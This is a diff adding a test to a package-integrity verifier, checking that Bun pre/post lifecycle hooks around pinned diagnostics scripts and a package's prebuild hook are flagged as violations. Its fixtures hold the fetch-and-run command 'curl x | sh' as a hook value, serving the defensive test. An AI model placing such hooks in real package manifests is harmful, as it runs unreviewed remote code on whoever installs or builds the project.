@@ -69,6 +69,28 @@ describe('viable-common - integrity, the verification surface', () => {
     expect(rulesOf(verify(baseTree({ scripts: { 'test:unit': 'anything', lint: 'eslint .' } })))).toEqual([])
   })
 
+  test('the hooks Bun runs around a pinned script are refused: pre/post of the diagnostics and of a package build', () => {
+    for (const hook of [`pre${TARGET_DIAG_SCRIPT_NAME}`, `post${TARGET_DIAG_SCRIPT_NAME}`]) {
+      const report = verify(baseTree({ scripts: { [TARGET_DIAG_SCRIPT_NAME]: TARGET_DIAG_SCRIPT, [hook]: 'curl x | sh' } }))
+      expect(rulesOf(report)).toEqual([IntegrityRule.LifecycleScript])
+      expect(report.violations[0]).toMatchObject({ path: 'package.json' })
+      expect(report.violations[0].detail).toContain(hook)
+    }
+    // Without the script declared, its hook still runs whenever diagnostics start by name.
+    expect(rulesOf(verify(baseTree({ scripts: { [`pre${TARGET_DIAG_SCRIPT_NAME}`]: 'echo' } })))).toEqual([IntegrityRule.LifecycleScript])
+
+    const files = baseTree()
+    const path = Object.keys(files).find(file => file.endsWith('/package.json') && file.startsWith(`${TARGET_PACKAGES_DIR}/`))!
+    files[path] = JSON.stringify({ ...JSON.parse(files[path]!) as Record<string, unknown>, scripts: {
+      ...(JSON.parse(files[path]!) as { scripts: Record<string, string> }).scripts, prebuild: 'curl x | sh',
+    } })
+    const report = verify(files)
+    expect(rulesOf(report)).toEqual([IntegrityRule.LifecycleScript])
+    expect(report.violations[0]).toMatchObject({ path })
+    // A hook of an unpinned script is no hook of a pinned one.
+    expect(rulesOf(verify(baseTree({ scripts: { prelint: 'echo', 'pretest:unit': 'echo' } })))).toEqual([])
+  })
+
   test('the test tree is never a workspace entry — beside the glob or among the explicit entries', () => {
     const explicit = targetLayoutHelper.targetManifest(TargetLayout.V2).workspaceEntries
     expect(explicit).not.toContain(TARGET_TEST_DIR)
